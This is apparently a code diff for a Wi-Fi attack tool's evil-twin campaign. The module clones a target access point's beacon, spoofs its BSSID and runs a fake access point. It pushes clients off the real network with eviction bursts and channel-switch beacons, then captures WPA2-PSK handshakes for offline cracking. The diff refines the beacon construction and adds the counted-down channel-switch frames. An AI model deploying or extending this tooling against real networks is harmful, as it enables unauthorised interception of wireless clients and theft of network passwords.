@@ -6,17 +6,18 @@ from __future__ import annotations
 import asyncio
 import logging
 import os
+import time
 from dataclasses import dataclass
 from pathlib import Path
 from typing import Optional
 
 from wifit3.dot11 import str_to_mac
-from wifit3.dot11.ap import beacon_clone
-from wifit3.dot11.csa import build_csa_beacon
+from wifit3.dot11.ap import ChannelSwitch, Encryption, build_beacon, parse_bss_config
+from wifit3.dot11.pmf import PmfPosture
 from wifit3.dot11.rsn import SAE_AKM_SUITES
 from wifit3.crack.handshake import PSK_CAPTURE_AKMS, crackable_captures
-from wifit3.dot11.pmf import PmfPosture
 from wifit3.models import AccessPoint
+from wifit3.wlan.array import WlanArray
 from wifit3.campaigns.campaign import Campaign
 from wifit3.campaigns.eviltwin.fake_ap import FakeAP
 from wifit3.campaigns.eviltwin.punter import Punter, PuntMode, BURST_SIZE, FRAME_GAP_SEC
@@ -50,6 +51,7 @@ class EvilTwinInput:
     punt_iface: object                       # may equal twin_iface (single-card)
     twin_channel: int
     twin_bssid: str                          # the twin's BSSID; equal to the target's spoofs it
+    ssid_bytes: bytes                        # the twin's SSID as sent
     punt_modes: tuple[PuntMode, ...] = ()    # enabled eviction techniques; empty = host only
     csa_channel: Optional[int] = None        # None resolves off the twin channel (see _make_punter)
     punt_period_sec: Optional[float] = 30.0  # None never punts (host only)
@@ -57,12 +59,12 @@ class EvilTwinInput:
 
 
 class EvilTwinCampaign(Campaign):
-    button_id = "btn-eviltwin"
-    key = "eviltwin"
-    idle_label = "EvilTwin"
-    run_label = "Stop EvilTwin"
-    idle_variant = "primary"
-    run_variant = "error"
+    button_id: str = "btn-eviltwin"
+    key: str = "eviltwin"
+    idle_label: str = "EvilTwin"
+    run_label: str = "Stop EvilTwin"
+    idle_variant: str = "primary"
+    run_variant: str = "error"
 
     @classmethod
     def visible(cls, ap: AccessPoint) -> bool:
@@ -94,13 +96,13 @@ class EvilTwinCampaign(Campaign):
                 f"[dim]probes: {stats.probes_direct} direct · "
                 f"{stats.probes_wildcard} wildcard[/dim]"]
 
-    def __init__(self, array, target, evil_input: EvilTwinInput):
+    def __init__(self, array: WlanArray, target: AccessPoint, evil_input: EvilTwinInput):
         if not target.last_beacon_frame:
             raise ValueError("EvilTwin needs a captured beacon to clone; none seen yet.")
         if not target.ssid:
             raise ValueError("EvilTwin needs a known SSID: target is hidden.")
         super().__init__(ap=target, array=array)
-        self.ssid_bytes = target.ssid_bytes or b""
+        self.ssid_bytes = evil_input.ssid_bytes
         self.target_channel = target.channel
         self.twin_iface = evil_input.twin_iface
         self.punt_iface = evil_input.punt_iface
@@ -110,8 +112,12 @@ class EvilTwinCampaign(Campaign):
         self.punt_period_sec = evil_input.punt_period_sec
         self.punt_once = evil_input.punt_once
         self.real_beacon = target.last_beacon_frame
-        self.twin_beacon = beacon_clone(self.real_beacon, self.twin_channel,
-                                        None if self.same_bssid else str_to_mac(self.twin_bssid))
+        self.twin_bss = parse_bss_config(self.real_beacon, self.twin_channel,
+                                         None if self.same_bssid else str_to_mac(self.twin_bssid),
+                                         encryption=Encryption.WPA2_PSK, ssid=self.ssid_bytes)
+        target_tsf = int.from_bytes(self.real_beacon[24:32], "little")
+        self.twin_beacon = build_beacon(self.twin_bss, target_tsf)
+        self.tsf_zero = target.last_beacon_time - target_tsf / 1_000_000
         self.punter = self._make_punter(evil_input, target.bssid)
         self.fakeap: Optional[FakeAP] = None
         self.captured = False
@@ -126,8 +132,8 @@ class EvilTwinCampaign(Campaign):
 
     async def _loop(self) -> None:
         self.captures_before_start = self._crackable_captures()
-        self.fakeap = FakeAP(self.twin_iface, str_to_mac(self.twin_bssid), self.ssid_bytes,
-                             self.twin_channel, self.twin_beacon, rx_source=self.twin_iface,
+        self.fakeap = FakeAP(self.twin_iface, self.twin_bss, self.tsf_zero,
+                             rx_source=self.twin_iface,
                              record_m1=self.array.record_injected_eapol)
         if self.same_bssid:
             self.array.ignore_stray_beacons(self.twin_bssid, self.twin_channel)
@@ -194,10 +200,11 @@ class EvilTwinCampaign(Campaign):
             await self.twin_iface.set_channel(self.target_channel)
 
     async def _csa_return(self) -> None:
-        """CSA the twin-channel clients back to the target's channel."""
+        """CSA the twin-channel clients back to the target's channel, counting down to the switch."""
         if self.twin_channel == self.target_channel:
             return
-        frame = build_csa_beacon(self.twin_beacon, self.target_channel, from_channel=self.twin_channel)
-        for _ in range(BURST_SIZE):
-            await self.twin_iface.send_no_wait(frame)
+        for count in range(BURST_SIZE - 1, -1, -1):
+            tsf = int((time.monotonic() - self.tsf_zero) * 1_000_000)   # the twin BSS's own clock
+            switch = ChannelSwitch(self.target_channel, count)
+            await self.twin_iface.send_no_wait(build_beacon(self.twin_bss, tsf, switch))
             await asyncio.sleep(FRAME_GAP_SEC)
